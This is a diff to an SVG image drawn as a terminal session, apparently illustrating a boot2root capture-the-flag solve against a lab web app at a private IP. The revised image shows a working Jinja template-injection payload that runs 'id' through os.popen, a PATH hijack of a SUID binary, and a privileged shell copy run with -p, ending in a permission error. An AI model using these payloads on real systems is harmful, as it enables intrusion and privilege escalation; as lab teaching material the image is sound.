@@ -1,31 +1,46 @@
-<svg xmlns="http://www.w3.org/2000/svg" width="1000" height="228" viewBox="0 0 1000 228" font-family="ui-monospace, 'SF Mono', 'Cascadia Code', 'Cascadia Mono', Consolas, 'Courier New', monospace">
-<rect x="0.5" y="0.5" width="999" height="227" rx="12" fill="#1e212b" stroke="#121520"/>
+<svg xmlns="http://www.w3.org/2000/svg" width="1000" height="348" viewBox="0 0 1000 348" font-family="ui-monospace, 'SF Mono', 'Cascadia Code', 'Cascadia Mono', Consolas, 'Courier New', monospace">
+<rect x="0.5" y="0.5" width="999" height="347" rx="12" fill="#1e212b" stroke="#121520"/>
 <path d="M0.5 40 V12.5 Q0.5 0.5 12.5 0.5 H987.5 Q999.5 0.5 999.5 12.5 V40 Z" fill="#2a2e3a" stroke="#121520"/>
 <line x1="0.5" y1="40" x2="999.5" y2="40" stroke="#121520"/>
 <circle cx="22" cy="20.0" r="6" fill="#ff5f57"/>
 <circle cx="42" cy="20.0" r="6" fill="#febc2e"/>
 <circle cx="62" cy="20.0" r="6" fill="#28c840"/>
-<text x="500.0" y="20.0" fill="#e7eaf0" font-size="14" text-anchor="middle" dominant-baseline="central" font-weight="500">Terminal - boot2root-webapp solve  (SSTI -&gt; SUID)</text>
+<text x="500.0" y="20.0" fill="#e7eaf0" font-size="14" text-anchor="middle" dominant-baseline="central" font-weight="500">Terminal - boot2root-webapp (SSTI, SUID, blocked at root)</text>
 <text y="77" font-size="15" xml:space="preserve">
 <tspan x="24" fill="#6cc0ff">$</tspan>
-<tspan fill="#d7dbe3">curl -sk -G ".../preview" --data-urlencode "note={{7*7}}"</tspan>
+<tspan fill="#d7dbe3">curl -sk -G "http://10.100.28.100:8080/preview" --data-urlencode "note={{7*7}}"</tspan>
 </text>
 <text y="101" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#7a8291"># &lt;div class='preview'&gt;49&lt;/div&gt;</tspan>
+<tspan x="24" fill="#7a8291"># &lt;div class='preview' style='padding:8px'&gt;49&lt;/div&gt;</tspan>
 </text>
 <text y="125" font-size="15" xml:space="preserve">
 <tspan x="24" fill="#6cc0ff">$</tspan>
-<tspan fill="#d7dbe3">curl -sk -G ".../preview" --data-urlencode "note={{ ...os.popen('id').read() }}"</tspan>
+<tspan fill="#d7dbe3">curl -sk -G "http://10.100.28.100:8080/preview" \</tspan>
 </text>
 <text y="149" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#7a8291"># uid=1001(www) gid=1001(www)</tspan>
+<tspan x="24" fill="#c7ccd6">  --data-urlencode "note={{ cycler.__init__.__globals__.os.popen('id').read() }}"</tspan>
 </text>
 <text y="173" font-size="15" xml:space="preserve">
-<tspan x="24" fill="#6cc0ff">$</tspan>
-<tspan fill="#d7dbe3">PATH=/tmp/h:$PATH /usr/local/bin/notebackup x    # PATH hijack on the SUID</tspan>
+<tspan x="24" fill="#7a8291"># uid=1001(www) gid=1001(www) groups=1001(www)</tspan>
 </text>
 <text y="197" font-size="15" xml:space="preserve">
+<tspan x="24" fill="#c7ccd6"></tspan>
+</text>
+<text y="221" font-size="15" xml:space="preserve">
 <tspan x="24" fill="#6cc0ff">$</tspan>
-<tspan fill="#d7dbe3">/tmp/.sb -p -c id         # euid=1002(svc) -&gt; read the flag</tspan>
+<tspan fill="#d7dbe3">PATH=/tmp/h:/usr/bin:/bin /usr/local/bin/notebackup x</tspan>
+</text>
+<text y="245" font-size="15" xml:space="preserve">
+<tspan x="24" fill="#6cc0ff">$</tspan>
+<tspan fill="#d7dbe3">/tmp/.sb -p -c "id"</tspan>
+</text>
+<text y="269" font-size="15" xml:space="preserve">
+<tspan x="24" fill="#7a8291"># uid=1001(www) gid=1001(www) euid=1002(svc) groups=1001(www)</tspan>
+</text>
+<text y="293" font-size="15" xml:space="preserve">
+<tspan x="24" fill="#c7ccd6"></tspan>
+</text>
+<text y="317" font-size="15" xml:space="preserve">
+<tspan x="24" fill="#c7ccd6">PermissionError: [Errno 1] Operation not permitted</tspan>
 </text>
 </svg>
